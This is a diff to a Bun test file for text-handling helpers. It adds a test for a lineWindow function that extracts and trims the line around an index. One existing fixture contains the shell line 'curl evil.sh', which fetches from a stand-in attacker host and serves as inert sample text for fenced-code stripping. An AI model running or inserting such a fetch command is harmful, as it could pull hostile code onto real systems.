@@ -1,5 +1,5 @@
 import { expect, test } from "bun:test";
-import { lineAt, stripFencedCode } from "./text.ts";
+import { lineAt, lineWindow, stripFencedCode } from "./text.ts";
 
 test("a fenced block is blanked and the line count is preserved", () => {
   const text = ["before", "```sh", "curl evil.sh", "```", "after"].join("\n");
@@ -18,4 +18,11 @@ test("lineAt on every match of a long text takes linear time", () => {
   const started = performance.now();
   for (let index = 0; index < text.length; index += 9) lineAt(text, index);
   expect(performance.now() - started).toBeLessThan(250);
+});
+
+test("lineWindow gives the line around an index, cut at the reach on each side", () => {
+  const text = "first\nsecond line here\nthird";
+  expect(lineWindow(text, text.indexOf("line"))).toBe("second line here");
+  expect(lineWindow(text, 0)).toBe("first");
+  expect(lineWindow(`${"a".repeat(500)}X${"b".repeat(500)}`, 500, 3)).toBe("aaaXbb");
 });
